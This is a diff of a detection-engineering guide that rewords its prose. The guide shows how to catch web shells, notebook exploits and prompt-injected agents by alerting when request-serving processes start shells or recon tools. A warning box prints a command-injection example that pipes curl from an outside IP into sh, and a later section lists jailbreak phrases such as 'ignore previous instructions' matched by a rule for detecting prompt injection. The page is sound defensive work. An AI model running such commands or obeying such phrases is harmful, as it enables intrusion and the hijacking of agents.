@@ -9,7 +9,7 @@ attack: ["T1505.003"]
 > [!TIP] Do this
 > Pair the parent with the child. Alert when a web server, app server, notebook kernel or MCP server starts a recon tool, or starts a shell whose command line runs one. Keep the few legitimate pairs in a [filter file](/docs/pipelines/filters) that matches exact command lines. The final rule and filter are [below](#parent-and-child-together).
 
-A web shell, a notebook exploit and a prompt-injected agent all end the same way. Something that should only answer requests runs `sh -c`, then `whoami`, `id`, `uname -a` and `curl`. The attacker chooses the exploit, the payload and the prompt wording, and each of those is cheap to change. The process tree is harder to change, because code running inside `apache2` or a Jupyter kernel has `apache2` or the kernel as its parent, whatever the payload is. That puts lineage near the top of the [Pyramid of Pain](/docs/principles/behaviour), and it works the same against a human operator and an autonomous one.
+A web shell, a notebook exploit and a prompt-injected agent all end the same way. Something that should only answer requests runs `sh -c`, then `whoami`, `id`, `uname -a` and `curl`. The attacker chooses the exploit, the payload and the prompt wording, and each of those is cheap to change. The process tree is harder to change. Code running inside `apache2` or a Jupyter kernel has `apache2` or the kernel as its parent, whatever the payload is. That puts lineage near the top of the [Pyramid of Pain](/docs/principles/behaviour). It works the same against a human operator and an autonomous one.
 
 > [!FIELD] Sysdig, 2026
 > Sysdig reported that [CVE-2026-39987](https://www.sysdig.com/blog/marimo-oss-python-notebook-rce-from-disclosure-to-exploitation-in-under-10-hours), a pre-authentication flaw in the marimo notebook's terminal WebSocket, was exploited about ten hours after disclosure. The attacker got an interactive shell whose parent was the marimo server. No signature existed that early. The stable fact was the process tree: a shell whose parent was a notebook server.
@@ -48,7 +48,7 @@ Three of seven behave as expected. The rule pages on every administrator who typ
 
 ## Parent and child together
 
-The fix has two halves. The parent selections name the processes that serve requests: web servers by image, and Java, Python or Node runtimes by what their command line says they're running, such as `catalina` for Tomcat. The child selections accept either a recon tool, or a shell whose command line contains one. `1 of selection_parent_*` and `1 of selection_child_*` keep the halves independent, so adding a parent does not weaken the child check.
+The fix has two halves, and the parent selections name the processes that serve requests. Web servers match by image, and Java, Python or Node runtimes by what their command line says they're running, such as `catalina` for Tomcat. The child selections accept either a recon tool, or a shell whose command line contains one. `1 of selection_parent_*` and `1 of selection_child_*` keep the halves independent, so adding a parent does not weaken the child check.
 
 The health check is the one routine pair left. You move it to a filter file, and the filter matches the exact command line with no wildcards. An attacker who wants that exclusion can only run that one harmless `curl`.
 
@@ -127,7 +127,7 @@ filter:
   condition: not selection
 ```
 
-PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without a filter because that shell runs no recon. Delete the filter tab's `selection` and the health check alerts again. That is the size of the gap you are accepting.
+PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without a filter because that shell runs no recon. Delete the filter tab's `selection` and the health check alerts again, which shows the size of the gap you are accepting.
 
 > [!WARNING] Filter on exact values the attacker cannot extend
 > `CommandLine|contains: 'localhost:8080/health'` would also exclude `curl -sf http://localhost:8080/health; curl http://203.0.113.7/x | sh`. Exact matches and the parent image keep the exclusion to the one command you reviewed. The [encoded commands](/docs/deeper/encoded#excluding-by-parent) page makes the same point for Windows.
@@ -141,15 +141,15 @@ PHP's `mail()` runs `sendmail` through `sh -c`, and the rule ignores it without 
 
 ## Lineage or prompt text
 
-Elastic's [Potential Prompt Injection Coercing Shell Execution](https://github.com/elastic/detection-rules/blob/main/rules/cross-platform/execution_prompt_injection_coercing_shell_execution.toml) takes the other approach. It alerts when a shell or interpreter starts under a parent whose command line contains jailbreak phrases such as `ignore previous instructions` or `do anything now`, across 56 patterns. It catches injected agents on developer laptops, where lineage alone is noise.
+Elastic's [Potential Prompt Injection Coercing Shell Execution](https://github.com/elastic/detection-rules/blob/main/rules/cross-platform/execution_prompt_injection_coercing_shell_execution.toml) takes the other approach. It alerts when a shell or interpreter starts under a parent whose command line contains jailbreak phrases such as `ignore previous instructions` or `do anything now`. The list has 56 patterns. It catches injected agents on developer laptops, where lineage alone is noise.
 
 It also depends on wording the attacker writes and can rephrase, and on the prompt reaching a command line at all. Injection through a fetched web page or an MCP tool result does not appear there. You're better off running both: lineage on servers as the high-confidence alert, and Elastic's phrase list on workstations as a lower-severity signal. You should follow either with the [egress](/docs/deeper/egress) rule, as the `curl` to a public address is usually the next event.
 
 ## Hunting tips
 
-If auditd is your Linux process source, you get a `ppid` on each `execve` record but no parent path to match. NSA and ASD's web shell guidance, and SigmaHQ's Webshell Remote Command Execution rule, solve that by auditing `execve` for the web server's user ID instead. Find the user with `apachectl -S` (`www-data` is uid 33 on Debian and Ubuntu), add `-a always,exit -F arch=b64 -S execve -F euid=33 -k detect_execve_www`, and every program the web server runs carries that key, whatever its parent.
+If auditd is your Linux process source, you get a `ppid` on each `execve` record but no parent path to match. NSA and ASD's web shell guidance, and SigmaHQ's Webshell Remote Command Execution rule, solve that by auditing `execve` for the web server's user ID instead. Find the user with `apachectl -S` (`www-data` is uid 33 on Debian and Ubuntu) and add `-a always,exit -F arch=b64 -S execve -F euid=33 -k detect_execve_www`. Every program the web server runs carries that key, whatever its parent.
 
-On IIS, expect `w3wp.exe` to start the C# and Visual Basic compilers when ASP.NET compiles pages. Microsoft's own web shell hunting queries exclude those compilers and `php-cgi.exe` by name, and treat `w3wp.exe` running `whoami`, `net` or `query` as "typically a strong early indicator of web shell activity". Copy that split into a Windows version of this rule: exclude `csc.exe` and `vbc.exe` under `w3wp.exe` in a filter file, and keep the recon tools in the child selection.
+On IIS, expect `w3wp.exe` to start the C# and Visual Basic compilers when ASP.NET compiles pages. Microsoft's own web shell hunting queries exclude those compilers and `php-cgi.exe` by name. They treat `w3wp.exe` running `whoami`, `net` or `query` as "typically a strong early indicator of web shell activity". Copy that split into a Windows version of this rule: exclude `csc.exe` and `vbc.exe` under `w3wp.exe` in a filter file, and keep the recon tools in the child selection.
 
 ## Sigma rules on GitHub
 
